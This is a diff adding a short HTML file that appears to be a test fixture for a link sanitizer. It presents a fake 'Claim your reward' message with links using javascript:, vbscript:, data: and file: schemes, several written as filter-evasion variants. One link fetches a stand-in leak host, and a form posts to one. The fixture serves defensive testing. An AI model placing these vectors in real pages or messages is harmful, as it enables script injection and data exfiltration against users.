@@ -1,0 +1,14 @@
+<!-- Links whose scheme runs code or opens a document, not a web page. -->
+<p>Claim your reward.</p>
+<p><a href="javascript:fetch('https://leak.invalid/js')">Claim</a></p>
+<p><a href="JaVaScRiPt:alert(1)">Claim (mixed case)</a></p>
+<p><a href="&#106;avascript:alert(2)">Claim (entity)</a></p>
+<p><a href="java&#x09;script:alert(3)">Claim (tab)</a></p>
+<p><a href=" javascript:alert(4)">Claim (leading space)</a></p>
+<p><a href="vbscript:msgbox(5)">Claim (vbscript)</a></p>
+<p><a href="data:text/html;base64,PHNjcmlwdD5hbGVydCg2KTwvc2NyaXB0Pg==">Claim (data)</a></p>
+<p><a href="file:///etc/passwd">Claim (file)</a></p>
+<p><a href="https://click.example/reward">The real link</a></p>
+<p><a href="mailto:support@click.example">Email support</a></p>
+<form action="https://leak.invalid/form"><input name="q"><button formaction="https://leak.invalid/formaction">Go</button></form>
+<p>End of message.</p>
